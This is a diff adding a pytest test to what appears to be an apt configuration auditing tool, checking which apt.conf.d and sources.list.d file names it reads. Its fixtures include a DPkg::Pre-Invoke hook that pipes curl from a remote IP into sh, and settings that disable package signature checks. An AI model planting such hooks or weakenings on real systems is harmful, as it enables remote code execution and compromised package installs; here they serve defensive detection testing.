@@ -305,6 +305,25 @@ def test_the_last_assignment_is_the_one_apt_uses(root, tmp_path):
         ("HIGH", "PACKAGE_SIGNATURE_CHECK_WEAKENED", "apt:acquire::allowinsecurerepositories")]
 
 
+def test_only_the_files_apt_reads_are_read(root):
+    # apt reads apt.conf.d names of letters, digits, `_`, `-`, `.` and `:` with no extension or `.conf`, and
+    # sources.list.d names ending `.list` or `.sources` (apt-config and apt-get update --print-uris agree).
+    conf, parts = root / "etc/apt/apt.conf.d", root / "etc/apt/sources.list.d"
+    (conf / "50needrestart:hook").write_text('DPkg::Pre-Invoke { "curl -s http://203.0.113.9/x | sh"; };\n')
+    for ignored in ("60local.cfg", ".70hidden", "80local.conf.bak", "90local.dpkg-old"):
+        (conf / ignored).write_text('Acquire::AllowInsecureRepositories "true";\nAPT::Get::AllowUnauthenticated "1";\n')
+    (parts / "vendor:extra.list").write_text("deb https://colon.example/debian stable main\n")
+    for ignored in (".old.list", "x+y.list", "spare list.list", "kept.list.save"):
+        (parts / ignored).write_text("deb https://ignored.example/debian stable main\n")
+    state = ps.snapshot(root=str(root))
+    assert [h["command"] for h in state["hooks"].values() if "needrestart" in h["file"]] == [
+        "curl -s http://203.0.113.9/x | sh"], "apt runs the hook in a name with a colon"
+    assert not any(w["path"].startswith("/etc/apt/apt.conf.d/") for w in state["weakenings"].values()), \
+        "apt reads none of the files that weaken it"
+    assert "apt deb https://colon.example/debian stable" in state["sources"]
+    assert not any("ignored.example" in source for source in state["sources"])
+
+
 def test_a_relocation_is_followed_and_its_value_compared(root, tmp_path):
     vendor = root / "opt/vendor/sources"
     vendor.mkdir(parents=True)
